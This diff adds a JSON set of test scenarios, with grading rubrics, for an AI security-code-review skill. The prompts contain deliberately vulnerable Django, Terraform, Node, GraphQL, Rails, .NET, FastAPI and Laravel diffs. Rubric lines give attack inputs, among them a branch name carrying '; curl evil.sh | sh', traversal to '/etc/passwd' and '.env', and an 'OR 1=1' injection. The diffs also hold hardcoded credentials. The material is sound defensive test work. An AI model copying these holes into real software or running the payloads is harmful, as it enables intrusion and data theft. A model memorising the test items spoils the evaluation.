@@ -1,0 +1,126 @@
+{
+  "format_version": 1,
+  "skill": "adversarial-code-review-pass-security",
+  "batch": "rules-n1",
+  "generated_at": "2026-11-16T21:22:37.073Z",
+  "model": "claude-sonnet-5-5",
+  "skills_version": "konductor",
+  "rules_sha256": "e604e1e280d78b2ebad631bf40491aa3c1ae93db9d4425c0a4555353ab84f363",
+  "scenarios": [
+    {
+      "id": "adversarial-code-review-pass-security-rules-1",
+      "title": "Helpdesk export view added next to guarded views",
+      "target_section": "Codebase awareness",
+      "prompt": "Can you read through this Django REST diff from our helpdesk app before I approve it? Every view we have uses `permission_classes = [IsAuthenticated, IsAgentOfTenant]`, and `IsAgentOfTenant` is what makes sure an agent only sees their own tenant's data. This PR adds a CSV-ish export endpoint for tickets.\n\n```diff\n--- a/helpdesk/views.py\n+++ b/helpdesk/views.py\n@@ -10,3 +10,9 @@\n class TicketListView(ListAPIView):\n     permission_classes = [IsAuthenticated, IsAgentOfTenant]\n     serializer_class = TicketSerializer\n+\n+class TicketExportView(APIView):\n+    def get(self, request, tenant_id):\n+        log.info(\"export requested params=%s headers=%s\", request.query_params, dict(request.headers))\n+        qs = Ticket.objects.filter(tenant_id=tenant_id)\n+        return Response(TicketSerializer(qs, many=True).data)\n```\n\nAnd the route is added in urls.py as `path(\"tenants/<int:tenant_id>/export/\", TicketExportView.as_view())`. Let me know what worries you.",
+      "rubric": [
+        "Flags that TicketExportView declares no permission classes, so an unauthenticated caller could hit tenants/<id>/export/ and pull ticket data.",
+        "Describes the cross-tenant scenario: tenant_id comes from the URL, so any logged-in or anonymous caller can iterate ids and read other tenants' tickets.",
+        "Fix is to reuse the permission_classes of IsAuthenticated plus IsAgentOfTenant that the sibling views already declare, rather than a newly designed access check.",
+        "Flags the log.info call in TicketExportView.get that writes the full header dict and query params, noting cookies or Authorization values would land in the logs.",
+        "Each finding points to a place in views.py, gives a concrete scenario of what a caller does, and proposes a specific change."
+      ],
+      "why_skill_matters": "A new export view skips the permission classes that every sibling uses, takes a tenant id from the URL, and logs all headers. The user names the existing permission class, so the right fix is to apply it. Matters for r04, r09, r02."
+    },
+    {
+      "id": "adversarial-code-review-pass-security-rules-2",
+      "title": "GCP Terraform owner role and public bucket grant",
+      "target_section": "Severity guidance",
+      "prompt": "Security read on this infra PR please. It's a small one and Jonas says the CI pipeline kept hitting permission errors so he \"just bumped it\". The customer_exports bucket is, I think, only sample reports for the marketing site. Going to prod today.\n\n```diff\n--- a/infra/iam.tf\n+++ b/infra/iam.tf\n@@ -22,6 +22,11 @@\n resource \"google_project_iam_member\" \"ci_deployer\" {\n   project = var.project_id\n-  role    = \"roles/run.developer\"\n+  role    = \"roles/owner\"\n   member  = \"serviceAccount:${google_service_account.ci.email}\"\n }\n \n+resource \"google_storage_bucket_iam_member\" \"exports_public\" {\n+  bucket = google_storage_bucket.customer_exports.name\n+  role   = \"roles/storage.objectViewer\"\n+  member = \"allUsers\"\n+}\n--- a/.github/workflows/deploy.yml\n+++ b/.github/workflows/deploy.yml\n@@ -14,3 +14,4 @@\n       - name: Deploy\n         run: ./deploy.sh\n         env:\n+          SLACK_WEBHOOK: https://hooks.slack.com/services/T04K9X2QW/B05LM7ZP3/q8Vn2RkTz4YcJd6H\n```",
+      "rubric": [
+        "Flags that ci_deployer moves from roles/run.developer to roles/owner on the whole project, so a compromised pipeline or its credentials could control or delete everything in the project.",
+        "Flags the new allUsers objectViewer grant on the customer_exports bucket, saying anyone on the internet could read the exported customer files, and that the bucket name suggests more than marketing samples.",
+        "Flags the Slack webhook URL pasted in deploy.yml as a live credential in the repo and suggests moving it to a repository or secrets-store secret.",
+        "Treats the owner role and the public bucket as top-level problems despite the \"just bumped it\" and \"only sample reports\" framing, without downgrading them.",
+        "Each finding names the file and resource or line, a concrete abuse scenario, and a specific replacement such as a narrower role or removing the public member."
+      ],
+      "why_skill_matters": "A small diff with an owner role bump, a public bucket grant, and a webhook secret, with a casual framing that invites underrating. Matters for r07, r06, r11."
+    },
+    {
+      "id": "adversarial-code-review-pass-security-rules-3",
+      "title": "E2E support helpers with demo credentials and shell calls",
+      "target_section": "Out of scope",
+      "prompt": "PR title: \"e2e: support helpers\". It's only the test harness so I'd call it low risk, but the security sign-off box is mine to tick. Take a look?\n\n```diff\n--- /dev/null\n+++ b/e2e/support/env.js\n@@ -0,0 +1,7 @@\n+const { execSync } = require('child_process');\n+\n+exports.DEMO_USER = { email: 'qa+demo@example.com', password: 'Passw0rd!demo', apiKey: 'test_key_1234567890abcdef' };\n+exports.AWS_FAKE = { accessKeyId: 'AKIAIOSFODNN7EXAMPLE', accountId: '123456789012' };\n+\n+exports.checkoutBranch = (branch) => execSync(`git checkout ${branch} && git pull`).toString();\n+exports.seed = (dataset) => execSync(`psql $E2E_DB -c \"COPY items FROM '/seed/${dataset}.csv'\"`);\n```\n\nContext: in CI, `branch` comes from the PR's head branch name (we run on forks too), and `dataset` comes from a workflow_dispatch input that anyone with triage access can fill in. The runner has our deploy token in its environment.",
+      "rubric": [
+        "Does not report DEMO_USER, the test_key value, or the AWS_FAKE access key and account id as leaked secrets, or says they are obviously placeholder demo values.",
+        "Still reports checkoutBranch and seed in env.js as real problems even though the file is test support code.",
+        "Gives a concrete scenario for checkoutBranch, such as a fork branch name containing `; curl evil.sh | sh`, running commands on the runner that holds the deploy token, and recommends execFileSync with an argument array or validating the branch.",
+        "Notes that dataset is placed in the psql command and the file path unchecked, so a value like `../../etc/x` or a quote can alter the COPY statement, and recommends an allow-list of dataset names.",
+        "Rates the shell-command findings at real strength rather than dismissing them as test-only, and does not pad the review with invented complaints about the fixtures.",
+        "Each finding names env.js and a line, a concrete exploit scenario, and a specific fix."
+      ],
+      "why_skill_matters": "Placeholder credentials that look like secrets sit next to two helpers that build shell commands from attacker-controllable CI inputs. The user frames the PR as low risk. Matters for r08, r05, r11."
+    },
+    {
+      "id": "adversarial-code-review-pass-security-rules-4",
+      "title": "GraphQL books resolver with decoded cursor and mild-wording request",
+      "target_section": "Checker handoff",
+      "prompt": "Security review of this resolver please. Whatever you find, I'll forward to Tomas, who re-checks everything before it goes on the PR. He hates noisy reviews, so keep it to things you're sure of and keep the tone mild, I don't want to scare the author.\n\nWe have `decodeCursor` in `lib/cursor.js`, which verifies a signature on the cursor and throws on a bad one. The `filter` argument is a JSON string the frontend builds from the search box.\n\n```diff\n--- /dev/null\n+++ b/src/resolvers/books.js\n@@ -0,0 +1,13 @@\n+const { Book } = require('../models');\n+const { decodeCursor } = require('../lib/cursor');\n+\n+module.exports = {\n+  Query: {\n+    books: async (_, { after, filter }, ctx) => {\n+      const cur = after ? JSON.parse(Buffer.from(after, 'base64').toString()) : {};\n+      const q = { ...JSON.parse(filter || '{}'), ...(cur.id ? { _id: { $gt: cur.id } } : {}) };\n+      ctx.logger.info({ msg: 'books query', variables: ctx.variables, headers: ctx.req.headers });\n+      return Book.find(q).limit(25);\n+    },\n+  },\n+};\n```",
+      "rubric": [
+        "Flags that the `after` cursor is base64/JSON-decoded by hand and cur.id goes straight into the Mongo query, so a forged cursor could return other documents or inject operators.",
+        "Flags that the `filter` string is parsed and spread directly into Book.find, so a caller can send operators like $where or $regex to read or hang the query, and recommends an allow-list of fields or a schema check.",
+        "Points out that decodeCursor is imported but never used and says to call it in place of the inline decoding.",
+        "Flags the ctx.logger.info call that records ctx.req.headers and the variables, since tokens and search terms would be stored in logs.",
+        "States the findings at full strength in plain wording despite the request to keep it mild and only sure items, and does not drop the cursor or filter problems.",
+        "Each finding names resolver and line, a concrete attacker scenario, and a specific fix."
+      ],
+      "why_skill_matters": "A resolver with a hand-rolled cursor decode, a client-controlled Mongo filter, and logged headers, plus a request that nudges toward soft, hedged findings because someone else will verify. Matters for r03, r05, r09, r02, r11."
+    },
+    {
+      "id": "adversarial-code-review-pass-security-rules-5",
+      "title": "Rails grade export under the wrong base controller",
+      "target_section": "Output format",
+      "prompt": "Reviewing a new endpoint for our school portal. Everything under `Admin::` inherits from `Admin::BaseController`, which has `before_action :authenticate_admin!`. This PR adds a grade export for admins. Do a security review of it, I'll paste your findings into the PR.\n\n```diff\n--- /dev/null\n+++ b/app/controllers/admin/grade_exports_controller.rb\n@@ -0,0 +1,7 @@\n+class Admin::GradeExportsController < ApplicationController\n+  def create\n+    rows = Grade.where(\"school = '#{params[:school]}' AND term = ?\", params[:term])\n+    Rails.logger.info(\"export body=#{request.raw_post}\")\n+    send_data rows.to_csv, filename: \"grades.csv\"\n+  end\n+end\n```",
+      "rubric": [
+        "Flags that GradeExportsController inherits from ApplicationController instead of Admin::BaseController, so authenticate_admin! never runs and anyone could request every student's grades.",
+        "Fix is to inherit from Admin::BaseController to get the existing admin check, not to write a new authorization method.",
+        "Flags the interpolated params[:school] in the where string as SQL injection, with an example such as a school value containing `' OR 1=1 --`, and recommends placeholders for it as is already done for term.",
+        "Flags Rails.logger.info writing request.raw_post, since submitted parameters and any tokens in the body end up in the logs.",
+        "Each finding names the controller line, a concrete scenario, and a specific fix.",
+        "Each finding is a short entry whose opening line carries a severity rating and the file and line, followed by a separately labeled problem part and a separately labeled fix part."
+      ],
+      "why_skill_matters": "A new admin controller with the wrong superclass, one interpolated and one bound query parameter, and body logging. The user will paste findings into a PR, so a compact consistent entry layout is natural. Matters for r04, r09, r05, r02, plus layout."
+    },
+    {
+      "id": "adversarial-code-review-pass-security-rules-6",
+      "title": ".NET catalog diff run directly with prod password and role swap",
+      "target_section": "Usage",
+      "prompt": "No coordinator or other reviewers here, I just want you to run a security pass straight on this diff, it's for our catalog API on Azure. Other services get DB credentials via `builder.Configuration.AddAzureKeyVault(...)`, and there's a `Common.Cursor.Decode()` that checks the cursor signature. The dev settings file isn't in the diff, it only has local stuff.\n\n```diff\n--- a/src/Api/appsettings.Production.json\n+++ b/src/Api/appsettings.Production.json\n@@ -2,4 +2,5 @@\n   \"Logging\": { \"LogLevel\": { \"Default\": \"Warning\" } },\n+  \"ConnectionStrings\": { \"Main\": \"Server=tcp:prod-sql-eu.database.windows.net;Database=catalog;User Id=svc_catalog;Password=Zx7!pQ2mR9vLw4Tn;\" },\n   \"Storage\": { \"Account\": \"catalogprodeu\" },\n   \"AllowedHosts\": \"*\"\n }\n--- /dev/null\n+++ b/src/Api/Controllers/ItemsController.cs\n@@ -0,0 +1,11 @@\n+[ApiController, Route(\"items\")]\n+public class ItemsController : ControllerBase\n+{\n+    [HttpGet]\n+    public async Task<IActionResult> List([FromQuery] string next)\n+    {\n+        var last = next == null ? \"\" : Encoding.UTF8.GetString(Convert.FromBase64String(next));\n+        var rows = await _db.Items.FromSqlRaw(\"SELECT * FROM Items WHERE Sku > '\" + last + \"' ORDER BY Sku\").Take(50).ToListAsync();\n+        return Ok(rows);\n+    }\n+}\n--- a/infra/main.bicep\n+++ b/infra/main.bicep\n@@ -30,5 +30,5 @@\n resource apiIdentityRole 'Microsoft.Authorization/roleAssignments@2022-04-01' = {\n   name: guid(subscription().id, api.id, 'role')\n   properties: {\n-    roleDefinitionId: subscriptionResourceId('Microsoft.Authorization/roleDefinitions', 'acdd72a7-3385-48ef-bd42-f606fba81ae7')\n+    roleDefinitionId: subscriptionResourceId('Microsoft.Authorization/roleDefinitions', '8e3af657-a8ff-443c-a75c-2fe8c4bcb635')\n     principalId: api.identity.principalId\n```",
+      "rubric": [
+        "Flags the SQL password in the ConnectionStrings.Main value of appsettings.Production.json as a real credential committed to the repo and recommends loading it from Key Vault as the other services do.",
+        "Flags that `next` in ItemsController.List is base64-decoded and concatenated into the FromSqlRaw statement unvalidated, so a forged cursor can inject SQL and read other tables.",
+        "Recommends verifying the cursor with the existing Common.Cursor.Decode() instead of the inline Convert.FromBase64String handling.",
+        "Identifies that the role definition GUID in main.bicep changed to the Owner role (from the read-only Reader role) for the API's managed identity, so a compromised API could change or delete Azure resources, and recommends a narrow data-reader role.",
+        "Each finding names the file and line, a concrete scenario, and a specific fix."
+      ],
+      "why_skill_matters": "A direct run on a three-file diff. The production password sits in a one-line hunk, the cursor goes into raw SQL, and a role GUID swap hides a privilege jump. The user names the Key Vault and cursor helper. Matters for r06, r03, r09, r07."
+    },
+    {
+      "id": "adversarial-code-review-pass-security-rules-7",
+      "title": "Gym booking routes with one unguarded roster route",
+      "target_section": "Overview",
+      "prompt": "Could you give this a neutral security look? No need to go hunting for problems if there aren't any, I just want an honest read. It's a FastAPI service for a gym chain. Handlers use `require_member` or `require_staff` from `app.auth` for access, and database errors are turned into safe responses by `map_error`.\n\n```diff\n--- /dev/null\n+++ b/app/routes/classes.py\n@@ -0,0 +1,26 @@\n+from fastapi import APIRouter, Depends, HTTPException\n+from app.auth import require_member, require_staff\n+from app.db import db\n+from app.errors import map_error\n+\n+router = APIRouter()\n+\n+@router.get(\"/classes\")\n+def list_classes(user=Depends(require_member)):\n+    return db.fetch_all(\"SELECT id, name, starts_at FROM classes WHERE gym_id = %s\", (user.gym_id,))\n+\n+@router.post(\"/classes/{class_id}/book\")\n+def book(class_id: int, user=Depends(require_member)):\n+    try:\n+        db.execute(\"INSERT INTO bookings SET class_id = %s, member_id = %s\", (class_id, user.id))\n+    except Exception as e:\n+        raise map_error(e)\n+    return {\"ok\": True}\n+\n+@router.get(\"/classes/{class_id}/roster\")\n+def roster(class_id: int):\n+    return db.fetch_all(\"SELECT m.name, m.phone, m.email FROM bookings b JOIN members m ON m.id = b.member_id WHERE b.class_id = %s\", (class_id,))\n+\n+@router.delete(\"/classes/{class_id}\")\n+def cancel(class_id: int, user=Depends(require_staff)):\n+    db.execute(\"UPDATE classes SET cancelled = true WHERE id = %s\", (class_id,))\n```",
+      "rubric": [
+        "Flags that the roster route has no Depends(require_member) or require_staff, unlike every other route in the file.",
+        "Describes the consequence: anyone, even without logging in, can loop over class_id values and collect members' names, phone numbers and emails.",
+        "Fix is to add the existing require_staff (or require_member, with an explanation of which) dependency to roster, not a new mechanism.",
+        "Does not raise invented issues about the parameterized queries, the map_error handling, or the other guarded routes, so the roster route is the focus.",
+        "The finding names the roster function in classes.py, a concrete scenario, and a specific fix."
+      ],
+      "why_skill_matters": "A mostly clean file where one route lacks the dependency every other route has, with a neutral request that invites either padding or a clean bill of health. Matters for r04, r09, r11."
+    },
+    {
+      "id": "adversarial-code-review-pass-security-rules-8",
+      "title": "Laravel report download and CRM sync with dummy test constants",
+      "target_section": "What to look for",
+      "prompt": "Property-management app, Laravel. This PR adds a report download and a nightly CRM contact sync, plus tests. Please do a proper security review of the whole diff.\n\n```diff\n--- a/app/Http/Controllers/ReportController.php\n+++ b/app/Http/Controllers/ReportController.php\n@@ -8,3 +8,14 @@\n class ReportController extends Controller\n {\n+    public function download(Request $request)\n+    {\n+        $path = '/var/reports/' . $request->input('report');\n+        return response()->file($path);\n+    }\n+\n+    public function sync()\n+    {\n+        $resp = Http::withHeaders(['X-Api-Key' => 'live_9d8c7b6a5f4e3d2c1b0a'])->get('https://crm.partner.example/v2/contacts');\n+        Log::info('crm sync response', ['body' => $resp->body()]);\n+    }\n }\n--- /dev/null\n+++ b/tests/Feature/ReportTest.php\n@@ -0,0 +1,6 @@\n+<?php\n+const TEST_API_KEY = 'test_key_00000000';\n+const TEST_PASSWORD = 'secret123';\n+\n+it('downloads a report', fn () => $this->get('/reports?report=sample.pdf')->assertOk());\n+it('syncs', fn () => $this->post('/sync')->assertOk());\n```",
+      "rubric": [
+        "Flags that the report query value is appended to /var/reports/ and served with response()->file, so a value like `../../etc/passwd` or `../../app/.env` reads arbitrary files, and recommends basename or an allow-list plus a realpath check.",
+        "Flags the live_ CRM API key written in sync() as a real secret in source and recommends moving it to environment or secrets-manager configuration, with rotation.",
+        "Flags Log::info recording the full CRM response body, since it contains tenant and owner contact details that would be kept in logs.",
+        "Does not report TEST_API_KEY or TEST_PASSWORD in ReportTest.php as leaked secrets.",
+        "Each finding names the file and method or line, a concrete scenario, and a specific fix."
+      ],
+      "why_skill_matters": "A controller diff with file traversal, a literal live key, and a logged response body, next to obviously dummy test constants. Matters for r05, r06, r02, r08."
+    }
+  ]
+}
